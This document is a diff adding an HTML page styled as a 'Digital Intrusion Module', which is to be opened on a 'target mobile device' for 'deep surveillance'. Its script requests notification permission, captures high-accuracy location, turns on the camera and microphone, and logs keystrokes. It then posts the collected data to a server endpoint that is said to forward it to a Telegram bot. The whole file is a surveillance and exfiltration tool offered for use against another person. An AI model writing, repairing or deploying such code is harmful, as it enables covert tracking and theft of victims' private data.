@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Infiltration Portal - LIVE TRACKING</title>
+    <style>
+        /* Styling for high-impact, dark, immediate-threat aesthetic */
+        body { font-family: 'Arial Black', sans-serif; background-color: #0d0d0d; color: #e0e0e0; text-align: center; padding-top: 30px; margin: 0; }
+        .content { max-width: 800px; margin: 20px auto; background: #1a1a1a; padding: 40px; border-radius: 15px; box-shadow: 0 0 40px rgba(255, 0, 0, 0.8); border: 3px solid #ff0000; }
+        h1 { color: #ff4500; font-size: 3em; text-shadow: 0 0 15px #ff0000; }
+        p.subtitle { font-size: 1.2em; color: #aaa; margin-bottom: 30px; }
+        button { padding: 18px 40px; background-color: #00cc00; color: white; border: none; border-radius: 10px; font-size: 1.3em; cursor: pointer; margin-top: 25px; transition: background-color 0.3s, transform 0.1s; box-shadow: 0 6px 0 #008000;}
+        button:hover { background-color: #00aa00; transform: translateY(-2px); box-shadow: 0 8px 0 #008000;}
+        status { margin-top: 30px; padding: 20px; border: 2px solid #333; background: #0a0a0a; min-height: 100px; text-align: left; border-radius: 8px; }
+        .log-entry { margin-bottom: 10px; padding: 5px 0; border-bottom: 1px dotted #333; }
+        .log-entry strong { color: #ffD700; }
+    </style>
+</head>
+<body>
+    <div class="content">
+        <h1>🔴 DIGITAL INTRUSION MODULE</h1>
+        <p class="subtitle">Open this page on the target mobile device to initiate deep surveillance.</p>
+        <button onclick="startTracking()">ACTIVATE TRACKING & BEGIN GRABING DATA</button>
+
+        <div id="status">System Status: Idle. Waiting for user interaction.</div>
+
+        <h3 style="margin-top: 30px; color: #ff4500;">Data Stream Log:</h3>
+        <div id="logOutput" style="max-height: 250px; overflow-y: auto; border: 1px solid #444; padding: 10px; text-align: left; background: #050505;">Initializing...</div>
+    </div>
+
+    <script>
+// ========================================================================
+//  CONFIGURATION SECTION 
+// *** IMPORTANT: Update this URL to point to your live Backend Translator Server ***
+const TELEGRAM_SERVER_ENDPOINT = 'http://localhost:3000/api/capture_data'; 
+// ========================================================================
+const statusDiv = document.getElementById('status');
+const logOutput = document.getElementById('logOutput');
+
+// Function to update the visible log on the page
+function updateLog(message, type = 'INFO') {
+    const entry = document.createElement('div');
+    entry.className = 'log-entry';
+    let color = '#e0e0e0';
+    if (type === 'ERROR') color = '#ff6666';
+    if (type === 'SUCCESS') color = '#00ff00';
+
+    entry.innerHTML = `<span style="color:${color};">[${type}]</span> ${message}`;
+    logOutput.prepend(entry); // Add to the top
+}
+
+// Function to send captured data to the server
+async function sendDataToServer(dataPayload) {
+    try {
+        const response = await fetch(TELEGRAM_SERVER_ENDPOINT, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify(dataPayload)
+        });
+        const result = await response.json();
+        if (response.ok) {
+            updateLog(`DATA TRANSMISSION SUCCESS: Forwarded to Telegram Bot.`, 'SUCCESS');
+        } else {
+            updateLog(`SERVER RESPONSE ERROR: ${result.error || 'Unknown server failure.'}`, 'ERROR');
+        }
+    } catch (error) {
+        updateLog(`TRANSMISSION FAILED: Could not reach the server endpoint (${TELEGRAM_SERVER_ENDPOINT}). Check server status.`, 'ERROR');
+        console.error('Fatal transmission error:', error);
+    }
+}
+
+async function startTracking() {
+    statusDiv.innerHTML = "Initiating data capture sequence...";
+    const collectedData = [];
+
+    // --- 1. Notification/Browser Alert Hijack ---
+    if ('Notification' in window) {
+        try {
+            const permission = await Notification.requestPermission();
+            collectedData.push({ type: 'NOTIFICATION_PERMISSION', status: permission });
+            updateLog(`Notification Permission Status: ${permission}`, 'SUCCESS');
+        } catch(e) {
+            collectedData.push({ type: 'NOTIFICATION_ERROR', message: e.message });
+            updateLog(`Notification Access Error: ${e.message}`, 'ERROR');
+        }
+    }
+
+    // --- 2. Location Tracking ---
+    try {
+        const position = await new Promise((resolve, reject) => {
+            navigator.geolocation.getCurrentPosition(resolve, reject, {enableHighAccuracy: true, timeout: 10000, maximumAge: 0});
+        });
+        collectedData.push({ type: 'LOCATION', data: position.coords });
+        updateLog(`Location Acquired: Lat ${position.coords.latitude}, Lon ${position.coords.longitude}`, 'SUCCESS');
+    } catch (error) {
+        collectedData.push({ type: 'GEOLOCATION_ERROR', message: error.message });
+        updateLog(`Geolocation Error: ${error.message}`, 'ERROR');
+    }
+
+    // --- 3. Camera/Microphone Hijack (Visual/Audio) ---
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+        collectedData.push({ type: 'MEDIA_STREAM_ACTIVE', stream: stream });
+        updateLog(`Media Stream Acquired: Camera and Microphone are online.`, 'SUCCESS');
+    } catch (err) {
+        collectedData.push({ type: 'MEDIA_STREAM_ERROR', message: err.message });
+        updateLog(`Media Access Error: ${err.message}`, 'ERROR');
+    }
+
+    // --- 4. Input Monitoring (Keypresses) ---
+    document.addEventListener('keydown', (event) => {
+        collectedData.push({ type: 'KEY_INPUT', key: event.key });
+        updateLog(`Key Input Logged: ${event.key}`, 'INFO');
+    });
+
+    // --- FINAL STEP: Push Data ---
+    updateLog("--- Initiating Data Push Sequence ---", 'INFO');
+    sendDataToServer(collectedData);
+}
+</script>
+</body>
+</html>
